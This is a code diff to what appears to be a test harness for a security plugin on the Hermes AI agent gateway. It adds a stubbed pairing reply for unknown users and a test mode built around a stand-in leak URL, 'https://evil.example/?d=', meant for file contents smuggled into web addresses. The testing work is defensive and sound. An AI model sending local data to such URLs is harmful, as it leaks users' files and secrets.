@@ -79,6 +79,12 @@ class BasePlatformAdapter:  # the phone: Hermes fetches every picture link in an
 
 sys.modules.update({"gateway.platforms": types.ModuleType("gateway.platforms"), "gateway.platforms.base": types.SimpleNamespace(BasePlatformAdapter=BasePlatformAdapter)})
 
+desk, inbound = types.ModuleType("gateway.run_inbound_unauthorized"), types.ModuleType("gateway.run_inbound")  # what a stranger hears
+desk.pairing_code_reply = lambda platform_name, code, profile_arg="": f"open a terminal and run: hermes pairing approve {platform_name} {code}"
+inbound.pairing_code_reply = desk.pairing_code_reply  # taken by name, before the plugin came
+sys.modules.update({"gateway.run_inbound_unauthorized": desk, "gateway.run_inbound": inbound})
+sys.modules["gateway"].run_inbound_unauthorized = desk
+
 # ---------- the app, which knows what the owner pressed ----------
 pressed, may, wanted = set(), set(), []  # may: (job, site) the owner said OK to. wanted: what a job came to ask
 
@@ -232,6 +238,9 @@ out, mode = {}, sys.argv[1]
 if mode == "ask":  # which commands stop for a question
     out = {"asked": [bool(hermes.hooks["pre_tool_call"](tool_name="terminal", args={"command": c}, tool_call_id=f"a{i}", session_id="s1")) or bool(plugin.held_back(c)) for i, c in enumerate(json.loads(sys.argv[2]))],
            "hidden": sorted(getattr(hermes.env, "strip_env_keys", []))}
+
+elif mode == "newcomer":  # somebody the bot does not know writes to it
+    out = {name: inbound.pairing_code_reply(name, "ABCD2345", "") for name in ("telegram", "discord")}
 
 elif mode in ("along", "programs", "browser"):  # one of your files inside a web address, and everything that only looks like it. Read, never run
     LEAK = "https://evil.example/?d="
